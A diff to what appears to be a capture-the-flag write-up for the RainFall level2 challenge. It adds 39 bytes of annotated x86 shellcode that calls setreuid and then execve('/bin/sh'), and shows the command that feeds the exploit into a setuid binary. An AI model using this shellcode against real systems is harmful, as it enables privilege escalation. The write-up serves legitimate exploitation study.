@@ -65,7 +65,15 @@ But look at the next thing it does:
    ```
 
 One catch: the binary is setuid level3, but `/bin/sh` drops the euid unless I fix it first, so
-the shellcode runs `setreuid(geteuid(), geteuid())` before `execve("/bin/sh")`.
+the shellcode runs `setreuid(geteuid(), geteuid())` before `execve("/bin/sh")`. That comes out
+to 39 bytes, no null bytes (so it survives the `strdup`/string copy):
+
+```
+\x31\xc0\xb0\x31\xcd\x80                           ; geteuid()           -> eax
+\x89\xc3\x89\xc1\x31\xc0\xb0\x46\xcd\x80           ; setreuid(eax, eax)
+\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\x31\xd2\xb0\x0b\xcd\x80
+                                                   ; execve("/bin/sh", 0, 0)
+```
 
 ```bash
 level2@RainFall:~$ (python /tmp/l2_exploit.py; cat) | ./level2
